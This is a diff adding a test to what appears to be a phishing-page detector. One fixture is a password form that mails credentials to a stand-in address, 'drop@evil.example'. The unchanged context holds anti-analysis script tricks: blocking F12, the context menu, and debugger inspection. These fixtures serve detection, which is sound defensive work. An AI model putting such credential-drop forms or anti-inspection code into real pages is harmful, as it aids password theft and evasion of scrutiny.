@@ -89,6 +89,12 @@ describe("analyzePage", () => {
     expect(got).toEqual([]);
   });
 
+  it("flags password forms that submit by email", () => {
+    const page = analyzePage(`<form action="mailto:drop@evil.example" method="post"><input type="email"><input type="password"></form>`, new URL("https://evil-login.example/"));
+    expect(page.signals.map(s => s.id)).toContain("page.password_form_mailto");
+    expect(ids(`<form action="mailto:hello@bakery.example"><input name="name"><textarea name="order"></textarea></form>`, "https://bakery.example/")).toEqual([]);
+  });
+
   it("detects obfuscated scripts and anti-analysis tricks", () => {
     const got = ids(`<script>${OBFUSCATED_SCRIPT} document.addEventListener("keydown",e=>{if(e.keyCode==123){e.preventDefault()}});
       document.addEventListener("contextmenu", e => e.preventDefault()); setInterval(function(){debugger},100)</script>`);
